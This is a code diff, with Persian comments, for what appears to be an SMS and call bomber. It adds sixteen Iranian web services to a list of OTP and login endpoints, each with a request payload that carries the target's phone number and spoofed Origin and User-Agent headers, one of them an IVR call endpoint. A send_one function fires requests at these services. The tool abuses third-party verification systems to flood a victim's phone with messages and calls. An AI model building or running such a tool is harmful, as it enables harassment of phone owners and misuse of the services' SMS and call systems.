@@ -7,8 +7,6 @@ import os
 import re
 import json
 import time
-import hmac
-import hashlib
 import secrets
 import requests
 from threading import Thread
@@ -50,12 +48,15 @@ VERIFY_TOKENS = {}
 VERIFIED_USERS = {}
 TOKEN_TO_CHAT = {}
 
-TOKEN_TTL = 600  # ۱۰ دقیقه
+TOKEN_TTL = 600
 # ==========================================================
 
 
-# ================== سرویس‌ها (فقط SMS) ==================
+# ================== سرویس‌ها ==================
 DEFAULT_SERVICES = [
+    # ═══════════════════════════════════════════════
+    #    ۲۵ سرویس قبلی (SMS)
+    # ═══════════════════════════════════════════════
     {"name": "Tapsi", "method": "POST", "tags": ["sms", "ride"],
      "url": "https://tap33.me/api/v2/user",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
@@ -157,6 +158,40 @@ DEFAULT_SERVICES = [
      "url": "https://api.bale.ai/v1/users/login",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"phone_number": "{intl}", "send_type": "SMS"}},
+
+    # ═══════════════════════════════════════════════
+    #    ۱۶ سرویس جدید (از تست Pydroid)
+    # ═══════════════════════════════════════════════
+    {"name": "AliBaba", "method": "POST", "tags": ["sms", "travel"],
+     "url": "https://ws.alibaba.ir/api/v3/account/mobile/otp",
+     "headers": {"Content-Type": "application/json", "Accept": "application/json",
+                 "Origin": "https://www.alibaba.ir", "User-Agent": "{ua}"},
+     "payload": {"phoneNumber": "{local}"}},
+    {"name": "Snapp Drivers", "method": "POST", "tags": ["sms", "ride"],
+     "url": "https://digitalsignup.snapp.ir/oauth/drivers/api/v1/otp",
+     "headers": {"Content-Type": "application/json", "Accept": "application/json",
+                 "Origin": "https://digitalsignup.snapp.ir", "User-Agent": "{ua}"},
+     "payload": {"cellphone": "{local}"}},
+    {"name": "Irantik", "method": "POST", "tags": ["sms", "travel"],
+     "url": "https://www.irantic.com/api/login/request",
+     "headers": {"Content-Type": "application/json", "Accept": "application/json",
+                 "Origin": "https://www.irantic.com", "User-Agent": "{ua}"},
+     "payload": {"mobile": "{local}"}},
+    {"name": "IranAmLaak", "method": "POST", "tags": ["sms", "realestate"],
+     "url": "https://api.iranamlaak.net/authenticate/send/otp/to/mobile/via/sms",
+     "headers": {"Content-Type": "application/json", "Accept": "application/json",
+                 "Origin": "https://iranamlaak.net", "User-Agent": "{ua}"},
+     "payload": {"AgencyMobile": "{local}"}},
+    {"name": "Namava", "method": "POST", "tags": ["sms", "media"],
+     "url": "https://www.namava.ir/api/v1.0/accounts/registrations/by-phone/request",
+     "headers": {"Content-Type": "application/json", "Accept": "application/json",
+                 "Origin": "https://www.namava.ir", "User-Agent": "{ua}"},
+     "payload": {"UserName": "{local}"}},
+    {"name": "Gap (Call)", "method": "POST", "tags": ["call", "chat"],
+     "url": "https://core.gap.im/v1/user/add.json",
+     "headers": {"Content-Type": "application/json", "Accept": "application/json",
+                 "User-Agent": "{ua}"},
+     "payload": {"mobile": "{intl}", "type": "IVR"}},
 ]
 
 
@@ -358,7 +393,7 @@ def send_one(svc, ctx):
         return {"name": svc["name"], "status": 0, "ok": False, "error": type(e).__name__}
 
 
-# ================== HTML صفحه اصلی (SMS only) ==================
+# ================== HTML صفحه اصلی ==================
 HTML_APP = r"""
 <!DOCTYPE html>
 <html lang="fa" dir="rtl">
